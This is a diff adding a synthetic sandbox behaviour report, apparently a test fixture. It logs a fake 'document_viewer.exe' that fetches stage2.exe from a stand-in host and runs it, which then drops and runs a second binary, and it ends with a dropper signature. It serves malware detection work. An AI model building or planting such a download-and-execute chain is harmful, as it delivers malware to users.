@@ -1,0 +1,246 @@
+{
+ "synthetic": true,
+ "info": {
+  "version": "synthetic",
+  "package": "exe"
+ },
+ "target": {
+  "file": {
+   "name": "document_viewer.exe",
+   "sha256": "e18ac3087d903fbfc325ef3e308b75a285e2f0978ee36cf0526ba6f9a7851b86"
+  }
+ },
+ "behavior": {
+  "processes": [
+   {
+    "process_id": 5100,
+    "process_name": "document_viewer.exe",
+    "parent_id": 4,
+    "module_path": "C:\\Users\\analyst\\Downloads\\document_viewer.exe",
+    "first_seen": "2026-01-01 10:00:00,000",
+    "calls": [
+     {
+      "timestamp": "2026-01-01 10:00:00,000",
+      "category": "network",
+      "api": "GetAddrInfoW",
+      "return": "0x00000000",
+      "arguments": [
+       {
+        "name": "NodeName",
+        "value": "cdn.loader-demo.example"
+       }
+      ]
+     },
+     {
+      "timestamp": "2026-01-01 10:00:00,001",
+      "category": "network",
+      "api": "InternetConnectW",
+      "return": "0x00cc0004",
+      "arguments": [
+       {
+        "name": "ServerName",
+        "value": "cdn.loader-demo.example"
+       },
+       {
+        "name": "ServerPort",
+        "value": "80"
+       }
+      ]
+     },
+     {
+      "timestamp": "2026-01-01 10:00:00,002",
+      "category": "network",
+      "api": "HttpOpenRequestW",
+      "return": "0x00cc0008",
+      "arguments": [
+       {
+        "name": "InternetHandle",
+        "value": "0x00cc0004"
+       },
+       {
+        "name": "Path",
+        "value": "/files/stage2.exe"
+       },
+       {
+        "name": "Verb",
+        "value": "GET"
+       },
+       {
+        "name": "Flags",
+        "value": "0x00000000"
+       }
+      ]
+     },
+     {
+      "timestamp": "2026-01-01 10:00:00,003",
+      "category": "network",
+      "api": "HttpSendRequestW",
+      "return": "0x00000000",
+      "arguments": [
+       {
+        "name": "RequestHandle",
+        "value": "0x00cc0008"
+       }
+      ]
+     },
+     {
+      "timestamp": "2026-01-01 10:00:00,004",
+      "category": "network",
+      "api": "InternetReadFile",
+      "return": "0x00000000",
+      "arguments": [
+       {
+        "name": "RequestHandle",
+        "value": "0x00cc0008"
+       }
+      ]
+     },
+     {
+      "timestamp": "2026-01-01 10:00:00,005",
+      "category": "filesystem",
+      "api": "NtWriteFile",
+      "return": "0x00000000",
+      "arguments": [
+       {
+        "name": "HandleName",
+        "value": "C:\\Users\\analyst\\AppData\\Local\\Temp\\stage2.exe"
+       },
+       {
+        "name": "Buffer",
+        "value": "MZ\\x90\\x00\\x03"
+       }
+      ]
+     },
+     {
+      "timestamp": "2026-01-01 10:00:00,006",
+      "category": "system",
+      "api": "CreateProcessInternalW",
+      "return": "0x00000000",
+      "arguments": [
+       {
+        "name": "ApplicationName",
+        "value": "C:\\Users\\analyst\\AppData\\Local\\Temp\\stage2.exe"
+       },
+       {
+        "name": "CommandLine",
+        "value": "\"C:\\Users\\analyst\\AppData\\Local\\Temp\\stage2.exe\""
+       },
+       {
+        "name": "CreationFlags",
+        "value": "0x00000000"
+       },
+       {
+        "name": "ProcessId",
+        "value": "5200"
+       }
+      ]
+     }
+    ],
+    "threads": [],
+    "environ": {
+     "CommandLine": "\"C:\\Users\\analyst\\Downloads\\document_viewer.exe\""
+    }
+   },
+   {
+    "process_id": 5200,
+    "process_name": "stage2.exe",
+    "parent_id": 5100,
+    "module_path": "C:\\Users\\analyst\\AppData\\Local\\Temp\\stage2.exe",
+    "first_seen": "2026-01-01 10:00:00,000",
+    "calls": [
+     {
+      "timestamp": "2026-01-01 10:00:00,000",
+      "category": "filesystem",
+      "api": "NtWriteFile",
+      "return": "0x00000000",
+      "arguments": [
+       {
+        "name": "HandleName",
+        "value": "C:\\Users\\analyst\\AppData\\Local\\Temp\\plugin_a.exe"
+       },
+       {
+        "name": "Buffer",
+        "value": "MZ\\x90\\x00\\x03"
+       }
+      ]
+     },
+     {
+      "timestamp": "2026-01-01 10:00:00,001",
+      "category": "system",
+      "api": "CreateProcessInternalW",
+      "return": "0x00000000",
+      "arguments": [
+       {
+        "name": "ApplicationName",
+        "value": "C:\\Users\\analyst\\AppData\\Local\\Temp\\plugin_a.exe"
+       },
+       {
+        "name": "CommandLine",
+        "value": "\"C:\\Users\\analyst\\AppData\\Local\\Temp\\plugin_a.exe\""
+       },
+       {
+        "name": "CreationFlags",
+        "value": "0x00000000"
+       },
+       {
+        "name": "ProcessId",
+        "value": "5300"
+       }
+      ]
+     }
+    ],
+    "threads": [],
+    "environ": {
+     "CommandLine": "\"C:\\Users\\analyst\\AppData\\Local\\Temp\\stage2.exe\""
+    }
+   },
+   {
+    "process_id": 5300,
+    "process_name": "plugin_a.exe",
+    "parent_id": 5200,
+    "module_path": "C:\\Users\\analyst\\AppData\\Local\\Temp\\plugin_a.exe",
+    "first_seen": "2026-01-01 10:00:00,000",
+    "calls": [
+     {
+      "timestamp": "2026-01-01 10:00:00,000",
+      "category": "system",
+      "api": "NtDelayExecution",
+      "return": "0x00000000",
+      "arguments": [
+       {
+        "name": "Milliseconds",
+        "value": "1000"
+       }
+      ]
+     }
+    ],
+    "threads": [],
+    "environ": {
+     "CommandLine": "\"C:\\Users\\analyst\\AppData\\Local\\Temp\\plugin_a.exe\""
+    }
+   }
+  ],
+  "summary": {
+   "write_files": [
+    "C:\\Users\\analyst\\AppData\\Local\\Temp\\stage2.exe",
+    "C:\\Users\\analyst\\AppData\\Local\\Temp\\plugin_a.exe"
+   ],
+   "executed_commands": [
+    "\"C:\\Users\\analyst\\AppData\\Local\\Temp\\stage2.exe\"",
+    "\"C:\\Users\\analyst\\AppData\\Local\\Temp\\plugin_a.exe\""
+   ]
+  }
+ },
+ "signatures": [
+  {
+   "name": "dropper",
+   "description": "Drops a binary and executes it",
+   "severity": 2,
+   "data": [
+    {
+     "binary": "C:\\Users\\analyst\\AppData\\Local\\Temp\\stage2.exe"
+    }
+   ]
+  }
+ ]
+}
